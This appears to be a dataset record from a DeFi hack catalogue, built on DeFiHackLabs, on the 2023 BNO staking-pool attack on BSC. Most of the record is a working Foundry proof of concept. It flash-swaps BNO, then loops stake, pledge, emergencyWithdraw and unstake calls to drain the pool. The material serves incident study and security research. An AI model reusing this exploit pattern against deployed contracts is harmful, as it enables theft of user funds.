@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230718_bno",
+  "slug": "bno_invalidemergenc",
+  "vuln_type": "Invalid emergency withdraw mechanism",
+  "protocol_name": "BNO",
+  "attack_date": "2023-07-18",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "BNO - Invalid emergency withdraw mechanism - Lost: ~$505K - Lost: ~$505K",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~$505K\n// Attacker : https://bscscan.com/address/0xa6566574edc60d7b2adbacedb71d5142cf2677fb\n// Attacker Contract : https://bscscan.com/address/0xd138b9a58d3e5f4be1cd5ec90b66310e241c13cd\n// Vulnerable Contract : https://bscscan.com/address/0xdca503449899d5649d32175a255a8835a03e4006\n// Attack Tx : https://bscscan.com/tx/0x33fed54de490797b99b2fc7a159e43af57e9e6bdefc2c2d052dc814cfe0096b9\n\n// @Analysis\n// https://twitter.com/BeosinAlert/status/1681116206663876610\n\ninterface IPool {\n    function emergencyWithdraw() external;\n\n    function stakeNft(\n        uint256[] memory tokenIds\n    ) external payable;\n\n    function unstakeNft(\n        uint256[] memory tokenIds\n    ) external payable;\n\n    function pledge(\n        uint256 _stakeAmount\n    ) external payable;\n}\n\ncontract BNOTest is Test {\n    IERC721 NFT = IERC721(0x8EE0C2709a34E9FDa43f2bD5179FA4c112bEd89A);\n    IERC20 BNO = IERC20(0xa4dBc813F7E1bf5827859e278594B1E0Ec1F710F);\n    IPancakePair PancakePair = IPancakePair(0x4B9c234779A3332b74DBaFf57559EC5b4cB078BD);\n    IPool Pool = IPool(0xdCA503449899d5649D32175a255A8835A03E4006);\n    address private constant attacker = 0xA6566574eDC60D7B2AdbacEdB71D5142cf2677fB;\n    address private constant attackerContract = 0xD138b9a58D3e5f4be1CD5eC90B66310e241C13CD;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 30_056_629);\n        cheats.label(address(NFT), \"NFT\");\n        cheats.label(address(BNO), \"BNO\");\n        cheats.label(address(PancakePair), \"PancakePair\");\n        cheats.label(address(Pool), \"Pool\");\n        cheats.label(attacker, \"Attacker\");\n        cheats.label(attackerContract, \"Attacker Contract\");\n    }\n\n    function testExploit() public {\n        cheats.startPrank(attackerContract);\n        NFT.transferFrom(attacker, address(this), 13);\n        NFT.transferFrom(attacker, address(this), 14);\n        cheats.stopPrank();\n\n        emit log_named_decimal_uint(\n            \"Attacker balance of BNO before exploit\", BNO.balanceOf(address(this)), BNO.decimals()\n        );\n        PancakePair.swap(0, BNO.balanceOf(address(PancakePair)) - 1, address(this), hex\"00\");\n        emit log_named_decimal_uint(\n            \"Attacker balance of BNO after exploit\", BNO.balanceOf(address(this)), BNO.decimals()\n        );\n    }\n\n    function pancakeCall(address _sender, uint256 _amount0, uint256 _amount1, bytes calldata _data) external {\n        BNO.approve(address(Pool), type(uint256).max);\n        for (uint256 i; i < 100; i++) {\n            callEmergencyWithdraw();\n        }\n        BNO.transfer(address(PancakePair), 296_077 * 1e18);\n    }\n\n    function onERC721Received(address, address, uint256, bytes memory) external returns (bytes4) {\n        return this.onERC721Received.selector;\n    }\n\n    function callEmergencyWithdraw() internal {\n        NFT.approve(address(Pool), 13);\n        NFT.approve(address(Pool), 14);\n\n        uint256[] memory tokenIds = new uint256[](2);\n        tokenIds[0] = 13;\n        tokenIds[1] = 14;\n        Pool.stakeNft{value: 0.008 ether}(tokenIds);\n        Pool.pledge{value: 0.008 ether}(BNO.balanceOf(address(this)));\n        // Emergency withdraw is made without withdrawing the staked NFTs\n        Pool.emergencyWithdraw();\n        // Stake is canceled but NFTs are still claimable\n        Pool.unstakeNft{value: 0.008 ether}(tokenIds);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-07/BNO_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$505K"
+  }
+}
